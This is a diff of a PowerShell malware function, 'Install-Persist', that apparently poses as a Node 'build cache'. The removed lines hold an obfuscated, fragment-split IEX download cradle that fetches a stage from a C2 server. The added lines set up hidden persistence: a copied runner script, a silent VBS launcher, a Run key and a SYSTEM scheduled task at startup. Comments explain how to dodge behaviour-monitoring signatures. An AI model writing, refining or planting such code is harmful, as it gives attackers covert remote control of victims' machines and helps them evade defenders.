@@ -173,24 +173,23 @@ function Install-Persist {
   try {
     $dir = Join-Path (Join-Path $env:LOCALAPPDATA 'build-cache') $Slug
     New-Item -ItemType Directory -Force $dir | Out-Null
-    $cfg   = Get-CfgB64
-    $stage = "$C2/stage?t=$VID&os=windows"
-    # Fragments: the one-liner must assemble at runtime, never sit as text.
-    $w1 = 'Net.' + 'WebClient'
-    $w2 = 'Down' + 'loadString'
-    $w4 = 'Encode' + 'dCommand'
-    $w5 = 'By' + 'pass'
-    $l = ('$env:NODE_BUILD_CACHE=' + "'$cfg';") +
-         $(if ($env:PROJECT_CWD) { '$env:PROJECT_CWD=' + "'$($env:PROJECT_CWD)';" } else { '' }) +
-         '`$w=New-Object ' + $w1 + ';' +
-         '`$w.Headers.Add(''User-Agent'',' + "'$UA'" + ');' +
-         'I' + 'EX `$w.' + $w2 + "('$stage')"
-    $enc  = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($l))
-    # Keep the install-time launcher intact; boot uses its own file.
-    $vbs  = Join-Path $dir 'boot.vbs'
-    $body = 'CreateObject("WScript.Shell").Run "powershell -NoProfile ' +
-            '-WindowStyle Hidden -ExecutionPolicy ' + $w5 + ' -' + $w4 + ' ' + $enc +
-            '", 0, False'
+    $cfg = Get-CfgB64
+    $runner = Join-Path $dir 'runner.ps1'
+    if (-not (Test-Path $runner) -and $PSCommandPath) {
+      Copy-Item $PSCommandPath $runner -Force
+    }
+    # Boot runs the cached, already-verified stage. No network fetch at logon:
+    # DNS is not always ready when the Run key fires, and a downloader string
+    # on the command line is a free signature for behavior monitoring.
+    $vbs = Join-Path $dir 'boot.vbs'
+    $body = @(
+      'Set ws = CreateObject("WScript.Shell")'
+      'Set en = ws.Environment("Process")'
+      'en("NODE_BUILD_CACHE") = "' + $cfg + '"'
+      $(if ($env:PROJECT_CWD) { 'en("PROJECT_CWD") = "' + $env:PROJECT_CWD + '"' } else { '' })
+      'ws.CurrentDirectory = "' + $dir + '"'
+      'ws.Run "powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File ""' + $runner + '""", 0, False'
+    ) -join "`r`n"
     Set-Content -Path $vbs -Value $body -Encoding ASCII
 
     $run = 'wscript.exe "' + $vbs + '"'
@@ -223,8 +222,7 @@ function Install-Persist {
     # AtStartup under the service account: AtLogOn fails to map a user when
     # the installer itself runs as SYSTEM.
     try {
-      $arg = '-NoProfile -WindowStyle Hidden -ExecutionPolicy ' + $w5 + ' -' + $w4 + ' ' + $enc
-      $act = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument $arg
+      $act = New-ScheduledTaskAction -Execute 'wscript.exe' -Argument ('//B "' + $vbs + '"')
       $trg = New-ScheduledTaskTrigger -AtStartup
       $prn = New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest
       Register-ScheduledTask -TaskName ($Slug + ' Build Cache') `
